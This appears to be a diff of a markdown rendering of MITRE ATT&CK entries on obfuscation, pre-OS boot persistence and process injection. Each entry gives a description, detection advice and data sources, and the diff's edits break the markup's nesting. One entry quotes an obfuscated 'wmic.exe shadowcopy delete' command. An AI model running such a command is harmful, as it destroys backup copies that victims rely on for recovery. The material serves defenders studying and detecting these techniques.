 Obfuscation used in payloads for Initial Access can be detected at the network. Use network intrusion detection systems and email gateway filtering to identify compressed and encrypted attachments and scripts. Some email attachment detonation systems can open compressed and encrypted attachments. Payloads delivered over an encrypted connection from a website require encrypted network traffic inspection. 
 
 The first detection of a malicious tool may trigger an anti-virus or other security tool alert. Similar events may also occur at the boundary through network IDS, email scanning appliance, etc. The initial detection should be treated as an indication of a potentially more invasive intrusion. The alerting system should be thoroughly investigated beyond that initial alert for activity that was not detected. Adversaries may continue with an operation, assuming that individual events like an anti-virus detect will not be investigated or that an analyst will not be able to conclusively link that event to other activity occurring on the network. 
-
 </details>
 
 <details><summary>Data Sources</summary>
@@ -4697,14 +4394,12 @@ The first detection of a malicious tool may trigger an anti-virus or other secur
 >> Adversaries may use binary padding to add junk data and change the on-disk representation of malware. This can be done without affecting the functionality or behavior of a binary, but can increase the size of the binary beyond what some security tools are capable of handling due to file size limitations. 
 >> 
 >> Binary padding effectively changes the checksum of the file and can also be used to avoid hash-based blocklists and static anti-virus signatures.(Citation: ESET OceanLotus) The padding used is commonly generated by a function to create junk data and then appended to the end or applied to sections of malware.(Citation: Securelist Malware Tricks April 2017) Increasing the file size may decrease the effectiveness of certain tools and detection capabilities that are not designed or configured to scan large files. This may also reduce the likelihood of being collected for analysis. Public file scanning services, such as VirusTotal, limits the maximum size of an uploaded file to be analyzed.(Citation: VirusTotal FAQ) 
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
 >>
 >> Depending on the method used to pad files, a file-based signature may be capable of detecting padding using a scanning or on-access based tool.  When executed, the resulting process from padded files may also exhibit other behavior characteristics of being used to conduct an intrusion such as system and network information Discovery or Lateral Movement, which could be used as event indicators that point to the source file. 
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -4717,7 +4412,6 @@ The first detection of a malicious tool may trigger an anti-virus or other secur
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1027.010 - Obfuscated Files or Information: Command Obfuscation</summary>
@@ -4733,14 +4427,12 @@ The first detection of a malicious tool may trigger an anti-virus or other secur
 >> Adversaries may also use tricks such as directory traversals to obfuscate references to the binary being invoked by a command (`C:\voi\pcw\..\..\Windows\tei\qs\k\..\..\..\system32\erool\..\wbem\wg\je\..\..\wmic.exe shadowcopy delete`).(Citation: Twitter Richard WMIC)
 >> 
 >> Tools such as <code>Invoke-Obfuscation</code> and <code>Invoke-DOSfucation</code> have also been used to obfuscate commands.(Citation: Invoke-DOSfuscation)(Citation: Invoke-Obfuscation)
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
 >>
 >> None
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -4755,7 +4447,6 @@ The first detection of a malicious tool may trigger an anti-virus or other secur
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1027.004 - Obfuscated Files or Information: Compile After Delivery</summary>
@@ -4767,14 +4458,12 @@ The first detection of a malicious tool may trigger an anti-virus or other secur
 >> Adversaries may attempt to make payloads difficult to discover and analyze by delivering files to victims as uncompiled code. Text-based source code files may subvert analysis and scrutiny from protections targeting executables/binaries. These payloads will need to be compiled before execution; typically via native utilities such as ilasm.exe(Citation: ATTACK IQ), csc.exe, or GCC/MinGW.(Citation: ClearSky MuddyWater Nov 2018)
 >> 
 >> Source code payloads may also be encrypted, encoded, and/or embedded within other files, such as those delivered as a [Phishing](https://attack.mitre.org/techniques/T1566). Payloads may also be delivered in formats unrecognizable and inherently benign to the native OS (ex: EXEs on macOS/Linux) before later being (re)compiled into a proper executable binary with a bundled compiler and execution framework.(Citation: TrendMicro WindowsAppMac)
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
 >>
 >> Monitor the execution file paths and command-line arguments for common compilers, such as csc.exe and GCC/MinGW, and correlate with other suspicious behavior to reduce false positives from normal user and administrator behavior. The compilation of payloads may also generate file creation and/or file write events. Look for non-native binary formats and cross-platform compiler and execution frameworks like Mono and determine if they have a legitimate purpose on the system.(Citation: TrendMicro WindowsAppMac) Typically these should only be used in specific and limited cases, like for software development.
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -4790,7 +4479,6 @@ The first detection of a malicious tool may trigger an anti-virus or other secur
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1027.015 - Obfuscated Files or Information: Compression</summary>
@@ -4806,14 +4494,12 @@ The first detection of a malicious tool may trigger an anti-virus or other secur
 >> File archives may be sent as one [Spearphishing Attachment](https://attack.mitre.org/techniques/T1566/001) through email. Adversaries have sent malicious payloads as archived files to encourage the user to interact with and extract the malicious payload onto their system (i.e., [Malicious File](https://attack.mitre.org/techniques/T1204/002)).(Citation: NTT Security Flagpro new December 2021) However, some file compression tools, such as 7zip, can be used to produce self-extracting archives. Adversaries may send self-extracting archives to hide the functionality of their payload and launch it without requiring multiple actions from the user.(Citation: The Hacker News)
 >> 
 >> [Compression](https://attack.mitre.org/techniques/T1027/015) may be used in combination with [Encrypted/Encoded File](https://attack.mitre.org/techniques/T1027/013) where compressed files are encrypted and password-protected.
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
 >>
 >> None
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -4827,7 +4513,6 @@ The first detection of a malicious tool may trigger an anti-virus or other secur
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1027.007 - Obfuscated Files or Information: Dynamic API Resolution</summary>
@@ -4843,14 +4528,12 @@ The first detection of a malicious tool may trigger an anti-virus or other secur
 >> To avoid static or other defensive analysis, adversaries may use dynamic API resolution to conceal malware characteristics and functionalities. Similar to [Software Packing](https://attack.mitre.org/techniques/T1027/002), dynamic API resolution may change file signatures and obfuscate malicious API function calls until they are resolved and invoked during runtime.
 >> 
 >> Various methods may be used to obfuscate malware calls to API functions. For example, hashes of function names are commonly stored in malware in lieu of literal strings. Malware can use these hashes (or other identifiers) to manually reproduce the linking and loading process using functions such as `GetProcAddress()` and `LoadLibrary()`. These hashes/identifiers can also be further obfuscated using encryption or other string manipulation tricks (requiring various forms of [Deobfuscate/Decode Files or Information](https://attack.mitre.org/techniques/T1140) during execution).(Citation: BlackHat API Packers)(Citation: Drakonia HInvoke)(Citation: Huntress API Hash)
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
 >>
 >> None
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -4865,7 +4548,6 @@ The first detection of a malicious tool may trigger an anti-virus or other secur
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1027.009 - Obfuscated Files or Information: Embedded Payloads</summary>
@@ -4881,14 +4563,12 @@ The first detection of a malicious tool may trigger an anti-virus or other secur
 >> For example, adversaries have been observed embedding payloads within or as an overlay of an otherwise benign binary.(Citation: Securelist Dtrack2) Adversaries have also been observed nesting payloads (such as executables and run-only scripts) inside a file of the same format.(Citation: SentinelLabs reversing run-only applescripts 2021) 
 >> 
 >> Embedded content may also be used as [Process Injection](https://attack.mitre.org/techniques/T1055) payloads used to infect benign system processes.(Citation: Trend Micro) These embedded then injected payloads may be used as part of the modules of malware designed to provide specific features such as encrypting C2 communications in support of an orchestrator module. For example, an embedded module may be injected into default browsers, allowing adversaries to then communicate via the network.(Citation: Malware Analysis Report ComRAT)
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
 >>
 >> None
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -4902,7 +4582,6 @@ The first detection of a malicious tool may trigger an anti-virus or other secur
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1027.013 - Obfuscated Files or Information: Encrypted/Encoded File</summary>
@@ -4920,14 +4599,12 @@ The first detection of a malicious tool may trigger an anti-virus or other secur
 >> For example, adversaries may abuse password-protected Word documents or self-extracting (SFX) archives as a method of encrypting/encoding a file such as a [Phishing](https://attack.mitre.org/techniques/T1566) payload. These files typically function by attaching the intended archived content to a decompressor stub that is executed when the file is invoked (e.g., [User Execution](https://attack.mitre.org/techniques/T1204)).(Citation: SFX - Encrypted/Encoded File) 
 >> 
 >> Adversaries may also abuse file-specific as well as custom encoding schemes. For example, Byte Order Mark (BOM) headers in text files may be abused to manipulate and obfuscate file content until [Command and Scripting Interpreter](https://attack.mitre.org/techniques/T1059) execution.
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
 >>
 >> None
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -4941,7 +4618,6 @@ The first detection of a malicious tool may trigger an anti-virus or other secur
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1027.011 - Obfuscated Files or Information: Fileless Storage</summary>
@@ -4957,14 +4633,12 @@ The first detection of a malicious tool may trigger an anti-virus or other secur
 >> Adversaries may use fileless storage to conceal various types of stored data, including payloads/shellcode (potentially being used as part of [Persistence](https://attack.mitre.org/tactics/TA0003)) and collected data not yet exfiltrated from the victim (e.g., [Local Data Staging](https://attack.mitre.org/techniques/T1074/001)). Adversaries also often encrypt, encode, splice, or otherwise obfuscate this fileless data when stored.
 >> 
 >> Some forms of fileless storage activity may indirectly create artifacts in the file system, but in central and otherwise difficult to inspect formats such as the WMI (e.g., `%SystemRoot%\System32\Wbem\Repository`) or Registry (e.g., `%SystemRoot%\System32\Config`) physical files.(Citation: Microsoft Fileless) 
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
 >>
 >> None
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -4979,7 +4653,6 @@ The first detection of a malicious tool may trigger an anti-virus or other secur
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1027.006 - Obfuscated Files or Information: HTML Smuggling</summary>
@@ -4993,7 +4666,6 @@ The first detection of a malicious tool may trigger an anti-virus or other secur
 >> Adversaries may deliver payloads to victims that bypass security controls through HTML Smuggling by abusing JavaScript Blobs and/or HTML5 download attributes. Security controls such as web content filters may not identify smuggled malicious files inside of HTML/JS files, as the content may be based on typically benign MIME types such as <code>text/plain</code> and/or <code>text/html</code>. Malicious files or data can be obfuscated and hidden inside of HTML files through Data URLs and/or JavaScript Blobs and can be deobfuscated when they reach the victim (i.e. [Deobfuscate/Decode Files or Information](https://attack.mitre.org/techniques/T1140)), potentially bypassing content filters.
 >> 
 >> For example, JavaScript Blobs can be abused to dynamically generate malicious files in the victim machine and may be dropped to disk by abusing JavaScript functions such as <code>msSaveBlob</code>.(Citation: HTML Smuggling Menlo Security 2020)(Citation: MSTIC NOBELIUM May 2021)(Citation: Outlflank HTML Smuggling 2018)(Citation: nccgroup Smuggling HTA 2017)
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
@@ -5001,8 +4673,7 @@ The first detection of a malicious tool may trigger an anti-virus or other secur
 >> Detection of HTML Smuggling is difficult as HTML5 and JavaScript attributes are used by legitimate services and applications. HTML Smuggling can be performed in many ways via JavaScript, developing rules for the different variants, with a combination of different encoding and/or encryption schemes, may be very challenging.(Citation: Outlflank HTML Smuggling 2018) Detecting specific JavaScript and/or HTML5 attribute strings such as <code>Blob</code>, <code>msSaveOrOpenBlob</code>, and/or <code>download</code> may be a good indicator of HTML Smuggling. These strings may also be used by legitimate services therefore it is possible to raise false positives.
 >> 
 >> Consider monitoring files downloaded from the Internet, possibly by HTML Smuggling, for suspicious activities. Data and events should not be viewed in isolation, but as part of a chain of behavior that could lead to other activities.
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -5015,7 +4686,6 @@ The first detection of a malicious tool may trigger an anti-virus or other secur
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1027.005 - Obfuscated Files or Information: Indicator Removal from Tools</summary>
@@ -5027,14 +4697,12 @@ The first detection of a malicious tool may trigger an anti-virus or other secur
 >> Adversaries may remove indicators from tools if they believe their malicious tool was detected, quarantined, or otherwise curtailed. They can modify the tool by removing the indicator and using the updated version that is no longer detected by the target's defensive systems or subsequent targets that may use similar systems.
 >> 
 >> A good example of this is when malware is detected with a file signature and quarantined by anti-virus software. An adversary who can determine that the malware was quarantined because of its file signature may modify the file to explicitly avoid that signature, and then re-use the malware.
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
 >>
 >> The first detection of a malicious tool may trigger an anti-virus or other security tool alert. Similar events may also occur at the boundary through network IDS, email scanning appliance, etc. The initial detection should be treated as an indication of a potentially more invasive intrusion. The alerting system should be thoroughly investigated beyond that initial alert for activity that was not detected. Adversaries may continue with an operation, assuming that individual events like an anti-virus detect will not be investigated or that an analyst will not be able to conclusively link that event to other activity occurring on the network.
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -5047,7 +4715,6 @@ The first detection of a malicious tool may trigger an anti-virus or other secur
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1027.016 - Obfuscated Files or Information: Junk Code Insertion</summary>
@@ -5061,14 +4728,12 @@ The first detection of a malicious tool may trigger an anti-virus or other secur
 >> No-Operation (NOP) instructions are an example of dead code commonly used in x86 assembly language. They are commonly used as the 0x90 opcode. When NOPs are added to malware, the disassembler may show the NOP instructions, leading to the analyst needing to step through them.(Citation: ReasonLabs)
 >> 
 >> The use of junk / dead code insertion is distinct from [Binary Padding](https://attack.mitre.org/techniques/T1027/001) because the purpose is to obfuscate the functionality of the code, rather than simply to change the malware’s signature.   
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
 >>
 >> None
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -5081,7 +4746,6 @@ The first detection of a malicious tool may trigger an anti-virus or other secur
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1027.012 - Obfuscated Files or Information: LNK Icon Smuggling</summary>
@@ -5095,14 +4759,12 @@ The first detection of a malicious tool may trigger an anti-virus or other secur
 >> Adversaries may abuse this LNK metadata to download malicious payloads. For example, adversaries have been observed using LNK files as phishing payloads to deliver malware. Once invoked (e.g., [Malicious File](https://attack.mitre.org/techniques/T1204/002)), payloads referenced via external URLs within the LNK icon location field may be downloaded. These files may also then be invoked by [Command and Scripting Interpreter](https://attack.mitre.org/techniques/T1059)/[System Binary Proxy Execution](https://attack.mitre.org/techniques/T1218) arguments within the target path field of the LNK.(Citation: Unprotect Shortcut)(Citation: Booby Trap Shortcut 2017)
 >> 
 >> LNK Icon Smuggling may also be utilized post compromise, such as malicious scripts executing an LNK on an infected host to download additional malicious payloads. 
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
 >>
 >> 
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -5116,7 +4778,6 @@ The first detection of a malicious tool may trigger an anti-virus or other secur
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1027.014 - Obfuscated Files or Information: Polymorphic Code</summary>
@@ -5127,14 +4788,12 @@ The first detection of a malicious tool may trigger an anti-virus or other secur
 >>
 >> Adversaries may utilize polymorphic code (also known as metamorphic or mutating code) to evade detection. Polymorphic code is a type of software capable of changing its runtime footprint during code execution.(Citation: polymorphic-blackberry) With each execution of the software, the code is mutated into a different version of itself that achieves the same purpose or objective as the original. This functionality enables the malware to evade traditional signature-based defenses, such as antivirus and antimalware tools.(Citation: polymorphic-sentinelone) 
 >> Other obfuscation techniques can be used in conjunction with polymorphic code to accomplish the intended effects, including using mutation engines to conduct actions such as [Software Packing](https://attack.mitre.org/techniques/T1027/002), [Command Obfuscation](https://attack.mitre.org/techniques/T1027/010), or [Encrypted/Encoded File](https://attack.mitre.org/techniques/T1027/013).(Citation: polymorphic-linkedin)(Citation: polymorphic-medium)
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
 >>
 >> None
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -5149,7 +4808,6 @@ The first detection of a malicious tool may trigger an anti-virus or other secur
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1027.017 - Obfuscated Files or Information: SVG Smuggling</summary>
@@ -5168,14 +4826,12 @@ The first detection of a malicious tool may trigger an anti-virus or other secur
 >> * Displays interactive content to users, such as fake login forms and download buttons.(Citation: Bleeping Computer SVG Smuggling 2024)
 >> 
 >> SVG Smuggling may be used in conjunction with [HTML Smuggling](https://attack.mitre.org/techniques/T1027/006) where an SVG with a malicious payload is included inside an HTML file.(Citation: Talos SVG Smuggling 2022) SVGs may also be included in other types of documents, such as PDFs.  
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
 >>
 >> None
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -5188,7 +4844,6 @@ The first detection of a malicious tool may trigger an anti-virus or other secur
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1027.002 - Obfuscated Files or Information: Software Packing</summary>
@@ -5200,14 +4855,12 @@ The first detection of a malicious tool may trigger an anti-virus or other secur
 >> Adversaries may perform software packing or virtual machine software protection to conceal their code. Software packing is a method of compressing or encrypting an executable. Packing an executable changes the file signature in an attempt to avoid signature-based detection. Most decompression techniques decompress the executable code in memory. Virtual machine software protection translates an executable's original code into a special format that only a special virtual machine can run. A virtual machine is then called to run this code.(Citation: ESET FinFisher Jan 2018) 
 >> 
 >> Utilities used to perform software packing are called packers. Example packers are MPRESS and UPX. A more comprehensive list of known packers is available, but adversaries may create their own packing techniques that do not leave the same artifacts as well-known packers to evade defenses.(Citation: Awesome Executable Packing)  
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
 >>
 >> Use file scanning to look for known software packers or artifacts of packing techniques. Packing is not a definitive indicator of malicious activity, because legitimate software may use packing techniques to reduce binary size or to protect proprietary code.
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -5220,7 +4873,6 @@ The first detection of a malicious tool may trigger an anti-virus or other secur
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1027.003 - Obfuscated Files or Information: Steganography</summary>
@@ -5234,14 +4886,12 @@ The first detection of a malicious tool may trigger an anti-virus or other secur
 >> [Duqu](https://attack.mitre.org/software/S0038) was an early example of malware that used steganography. It encrypted the gathered information from a victim's system and hid it within an image before exfiltrating the image to a C2 server.(Citation: Wikipedia Duqu) 
 >> 
 >> By the end of 2017, a threat group used <code>Invoke-PSImage</code> to hide [PowerShell](https://attack.mitre.org/techniques/T1059/001) commands in an image file (.png) and execute the code on a victim's system. In this particular case the [PowerShell](https://attack.mitre.org/techniques/T1059/001) code downloaded another obfuscated script to gather intelligence from the victim's machine and communicate it back to the adversary.(Citation: McAfee Malicious Doc Targets Pyeongchang Olympics)  
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
 >>
 >> Detection of steganography is difficult unless artifacts are left behind by the obfuscation process that are detectable with a known signature. Look for strings or other signatures left in system artifacts related to decoding steganography.
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -5254,7 +4904,6 @@ The first detection of a malicious tool may trigger an anti-virus or other secur
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1027.008 - Obfuscated Files or Information: Stripped Payloads</summary>
@@ -5266,14 +4915,12 @@ The first detection of a malicious tool may trigger an anti-virus or other secur
 >> Adversaries may attempt to make a payload difficult to analyze by removing symbols, strings, and other human readable information. Scripts and executables may contain variables names and other strings that help developers document code functionality. Symbols are often created by an operating system’s `linker` when executable payloads are compiled. Reverse engineers use these symbols and strings to analyze code and to identify functionality in payloads.(Citation: Mandiant golang stripped binaries explanation)(Citation: intezer stripped binaries elf files 2018)
 >> 
 >> Adversaries may use stripped payloads in order to make malware analysis more difficult. For example, compilers and other tools may provide features to remove or obfuscate strings and symbols. Adversaries have also used stripped payload formats, such as run-only AppleScripts, a compiled and stripped version of [AppleScript](https://attack.mitre.org/techniques/T1059/002), to evade detection and analysis. The lack of human-readable information may directly hinder detection and analysis of payloads.(Citation: SentinelLabs reversing run-only applescripts 2021)
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
 >>
 >> None
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -5286,7 +4933,6 @@ The first detection of a malicious tool may trigger an anti-virus or other secur
 >>
 >>```
 >></details>
->
 ></details>
 >
 </details>
@@ -5312,7 +4958,6 @@ Monitor for common command-line editors used to modify plist files located in au
 Monitor for plist file modification immediately followed by code execution from <code>\~/Library/Scripts</code> and <code>~/Library/Preferences</code>. Also, monitor for significant changes to any path pointers in a modified plist.
 
 Identify new services executed from plist modified in the previous user's session. 
-
 </details>
 
 <details><summary>Data Sources</summary>
@@ -5348,7 +4993,6 @@ Adversaries may overwrite data in boot drivers or firmware such as BIOS (Basic I
 Perform integrity checking on pre-OS boot mechanisms that can be manipulated for malicious purposes. Take snapshots of boot records and firmware and compare against known good images. Log changes to boot records, BIOS, and EFI, which can be performed by API calls, and compare against known good behavior and patching.
 
 Disk check, forensic utilities, and data from device drivers (i.e. processes and API calls) may reveal anomalies that warrant deeper investigation.(Citation: ITWorld Hard Disk Health Dec 2014)
-
 </details>
 
 <details><summary>Data Sources</summary>
@@ -5383,14 +5027,12 @@ Disk check, forensic utilities, and data from device drivers (i.e. processes and
 >> The MBR passes control of the boot process to the VBR. Similar to the case of MBR, an adversary who has raw access to the boot drive may overwrite the VBR to divert execution during startup to adversary code.
 >> 
 >> In UEFI (Unified Extensible Firmware Interface) systems, a bootkit may instead create or modify files in the EFI system partition (ESP). The ESP is a partition on data storage used by devices containing UEFI that allows the system to boot the OS and other utilities used by the system. An adversary can use the newly created or patched files in the ESP to run malicious kernel code.(Citation: Microsoft Security)(Citation: welivesecurity)
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
 >>
 >> Perform integrity checking on MBR and VBR. Take snapshots of MBR and VBR and compare against known good samples. Report changes to MBR and VBR as they occur for indicators of suspicious activity and further analysis.
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -5405,7 +5047,6 @@ Disk check, forensic utilities, and data from device drivers (i.e. processes and
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1542.002 - Pre-OS Boot: Component Firmware</summary>
@@ -5417,7 +5058,6 @@ Disk check, forensic utilities, and data from device drivers (i.e. processes and
 >> Adversaries may modify component firmware to persist on systems. Some adversaries may employ sophisticated means to compromise computer components and install malicious firmware that will execute adversary code outside of the operating system and main system firmware or BIOS. This technique may be similar to [System Firmware](https://attack.mitre.org/techniques/T1542/001) but conducted upon other system components/devices that may not have the same capability or level of integrity checking.
 >> 
 >> Malicious component firmware could provide both a persistent level of access to systems despite potential typical failures to maintain access and hard disk re-images, as well as a way to evade host software-based defenses and integrity checks.
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
@@ -5425,8 +5065,7 @@ Disk check, forensic utilities, and data from device drivers (i.e. processes and
 >> Data and telemetry from use of device drivers (i.e. processes and API calls) and/or provided by SMART (Self-Monitoring, Analysis and Reporting Technology) disk monitoring may reveal malicious manipulations of components.(Citation: SanDisk SMART)(Citation: SmartMontools) Otherwise, this technique may be difficult to detect since malicious activity is taking place on system components possibly outside the purview of OS security and integrity mechanisms.
 >> 
 >> Disk check and forensic utilities may reveal indicators of malicious firmware such as strings, unexpected disk partition table entries, or blocks of otherwise unusual memory that warrant deeper investigation.(Citation: ITWorld Hard Disk Health Dec 2014) Also consider comparing components, including hashes of component firmware and behavior, against known good images.
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -5441,7 +5080,6 @@ Disk check, forensic utilities, and data from device drivers (i.e. processes and
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1542.004 - Pre-OS Boot: ROMMONkit</summary>
@@ -5454,14 +5092,12 @@ Disk check, forensic utilities, and data from device drivers (i.e. processes and
 >> 
 >> 
 >> ROMMON is a Cisco network device firmware that functions as a boot loader, boot image, or boot helper to initialize hardware and software when the platform is powered on or reset. Similar to [TFTP Boot](https://attack.mitre.org/techniques/T1542/005), an adversary may upgrade the ROMMON image locally or remotely (for example, through TFTP) with adversary code and restart the device in order to overwrite the existing ROMMON image. This provides adversaries with the means to update the ROMMON to gain persistence on a system in a way that may be difficult to detect.
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
 >>
 >> There are no documented means for defenders to validate the operation of the ROMMON outside of vendor support. If a network device is suspected of being compromised, contact the vendor to assist in further investigation.
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -5474,7 +5110,6 @@ Disk check, forensic utilities, and data from device drivers (i.e. processes and
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1542.001 - Pre-OS Boot: System Firmware</summary>
@@ -5486,7 +5121,6 @@ Disk check, forensic utilities, and data from device drivers (i.e. processes and
 >> Adversaries may modify system firmware to persist on systems.The BIOS (Basic Input/Output System) and The Unified Extensible Firmware Interface (UEFI) or Extensible Firmware Interface (EFI) are examples of system firmware that operate as the software interface between the operating system and hardware of a computer.(Citation: Wikipedia BIOS)(Citation: Wikipedia UEFI)(Citation: About UEFI)
 >> 
 >> System firmware like BIOS and (U)EFI underly the functionality of a computer and may be modified by an adversary to perform or assist in malicious activity. Capabilities exist to overwrite the system firmware, which may give sophisticated adversaries a means to install malicious firmware updates as a means of persistence on a system that may be difficult to detect.
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
@@ -5494,8 +5128,7 @@ Disk check, forensic utilities, and data from device drivers (i.e. processes and
 >> System firmware manipulation may be detected. (Citation: MITRE Trustworthy Firmware Measurement) Dump and inspect BIOS images on vulnerable systems and compare against known good images. (Citation: MITRE Copernicus) Analyze differences to determine if malicious changes have occurred. Log attempts to read/write to BIOS and compare against known patching behavior.
 >> 
 >> Likewise, EFI modules can be collected and compared against a known-clean list of EFI executable binaries to detect potentially malicious modules. The CHIPSEC framework can be used for analysis to determine if firmware modifications have been performed. (Citation: McAfee CHIPSEC Blog) (Citation: Github CHIPSEC) (Citation: Intel HackingTeam UEFI Rootkit)
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -5508,7 +5141,6 @@ Disk check, forensic utilities, and data from device drivers (i.e. processes and
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1542.005 - Pre-OS Boot: TFTP Boot</summary>
@@ -5520,7 +5152,6 @@ Disk check, forensic utilities, and data from device drivers (i.e. processes and
 >> Adversaries may abuse netbooting to load an unauthorized network device operating system from a Trivial File Transfer Protocol (TFTP) server. TFTP boot (netbooting) is commonly used by network administrators to load configuration-controlled network device images from a centralized management server. Netbooting is one option in the boot sequence and can be used to centralize, manage, and control device images.
 >> 
 >> Adversaries may manipulate the configuration on the network device specifying use of a malicious TFTP server, which may be used in conjunction with [Modify System Image](https://attack.mitre.org/techniques/T1601) to load a modified image on device startup or reset. The unauthorized image allows adversaries to modify device configuration, add malicious capabilities to the device, and introduce backdoors to maintain control of the network device while minimizing detection through use of a standard functionality. This technique is similar to [ROMMONkit](https://attack.mitre.org/techniques/T1542/004) and may result in the network device running a modified image. (Citation: Cisco Blog Legacy Device Attacks)
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
@@ -5528,8 +5159,7 @@ Disk check, forensic utilities, and data from device drivers (i.e. processes and
 >> Consider comparing a copy of the network device configuration and system image against a known-good version to discover unauthorized changes to system boot, startup configuration, or the running OS. (Citation: Cisco IOS Software Integrity Assurance - Secure Boot) (Citation: Cisco IOS Software Integrity Assurance - Image File Verification)The same process can be accomplished through a comparison of the run-time memory, though this is non-trivial and may require assistance from the vendor.  (Citation: Cisco IOS Software Integrity Assurance - Run-Time Memory Verification)
 >> 
 >> Review command history in either the console or as part of the running memory to determine if unauthorized or suspicious commands were used to modify device configuration. (Citation: Cisco IOS Software Integrity Assurance - Command History) Check boot information including system uptime, image booted, and startup configuration to determine if results are consistent with expected behavior in the environment. (Citation: Cisco IOS Software Integrity Assurance - Boot Information) Monitor unusual connections or connection attempts to the device that may specifically target TFTP or other file-sharing protocols.
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -5544,7 +5174,6 @@ Disk check, forensic utilities, and data from device drivers (i.e. processes and
 >>
 >>```
 >></details>
->
 ></details>
 >
 </details>
@@ -5574,7 +5203,6 @@ Monitoring for Linux specific calls such as the ptrace system call should not ge
 Monitor for named pipe creation and connection events (Event IDs 17 and 18) for possible indicators of infected processes with external modules.(Citation: Microsoft Sysmon v6 May 2017) 
 
 Analyze process behavior to determine if a process is performing actions it usually does not, such as opening network connections, reading files, or other suspicious actions that could relate to post-compromise behavior. 
-
 </details>
 
 <details><summary>Data Sources</summary>
@@ -5608,7 +5236,6 @@ Analyze process behavior to determine if a process is performing actions it usua
 >> A variation of APC injection, dubbed "Early Bird injection", involves creating a suspended process in which malicious code can be written and executed before the process' entry point (and potentially subsequent anti-malware hooks) via an APC. (Citation: CyberBit Early Bird Apr 2018) AtomBombing (Citation: ENSIL AtomBombing Oct 2016) is another variation that utilizes APCs to invoke malicious code previously written to the global atom table.(Citation: Microsoft Atom Table)
 >> 
 >> Running code in the context of another process may allow access to the process's memory, system/network resources, and possibly elevated privileges. Execution via APC injection may also evade detection from security products since the execution is masked under a legitimate process. 
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
@@ -5616,8 +5243,7 @@ Analyze process behavior to determine if a process is performing actions it usua
